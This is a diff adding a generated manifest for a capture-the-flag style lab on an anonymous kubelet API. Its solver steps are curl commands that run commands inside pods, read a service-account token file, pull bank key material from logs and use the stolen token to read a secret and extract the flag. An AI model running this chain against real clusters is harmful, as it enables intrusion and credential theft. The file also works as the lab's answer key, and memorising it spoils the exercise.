@@ -1,0 +1,48 @@
+# Generated from platform/labs/Web/web-11-12-kubelet-anonymous-api/lab.yaml by scripts/generate-lab-manifests.py.
+# Do not edit by hand; change the lab definition or the generator.
+lab_id: web-11-12-kubelet-anonymous-api
+track: Web
+difficulty: advanced
+source: platform/labs/Web/web-11-12-kubelet-anonymous-api/lab.yaml
+expected_services:
+- port: 80
+  protocol: tcp
+- port: 8080
+  protocol: tcp
+health_timeout_seconds: 60
+solver:
+  image: ocr-tester:latest
+  command: /tests/web-11-12-kubelet-anonymous-api.sh
+  steps:
+  - name: Kubelet health endpoint responds
+    command: curl -s -o /dev/null -w '%{http_code}' http://{target.kubelet}:8080/health
+    expect: '200'
+  - name: Anonymous kubelet request lists cluster pods
+    command: curl -s http://{target.kubelet}:8080/pods | grep -o 'settlement-engine-29943015-jrp7r' | head -n 1
+    expect: settlement-engine-29943015-jrp7r
+  - name: Anonymous kubelet run endpoint executes a command in a pod
+    command: curl -s -X POST "http://{target.kubelet}:8080/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=id" | grep -o 'uid=10001'
+    expect: uid=10001
+  - name: The mizanpay-api pod exposes its service-account token
+    command: curl -s -X POST "http://{target.kubelet}:8080/run/payments/mizanpay-api-6d9f7c8b5-x2k4/api?cmd=cat%20/var/run/secrets/kubernetes.io/serviceaccount/token"
+    expect: sa-mizanpay-api-4b7e9d
+  - name: The secrets API rejects an anonymous request
+    command: curl -s -o /dev/null -w '%{http_code}' http://{target.kubelet}:8080/api/v1/namespaces/payments/secrets
+    expect: '401'
+  - name: Settlement pod logs expose bank key material
+    command: curl -s http://{target.kubelet}:8080/logs/pods/settlement-engine-29943015-jrp7r | grep -o 'BANK_GATEWAY_KEY'
+    expect: BANK_GATEWAY_KEY
+  - name: The incident audit log records kubelet run requests
+    command: curl -s http://{target.kubelet}:8080/logs/incident | grep -o '10250/pods' | head -n 1
+    expect: 10250/pods
+  - name: The stolen service-account token reads the mizanpay-db secret
+    command: 'curl -s -H ''Authorization: Bearer sa-mizanpay-api-4b7e9d'' http://{target.kubelet}:8080/api/v1/namespaces/payments/secrets/mizanpay-db | grep -o ''OCR{[^}]*}'''
+    expect: '{flag}'
+expected_flag_count: 1
+expected_flag: '{flag}'
+forbidden_networks:
+- control-plane
+- database
+- other-learners
+max_memory_mb: 384
+max_cpu: 0.4
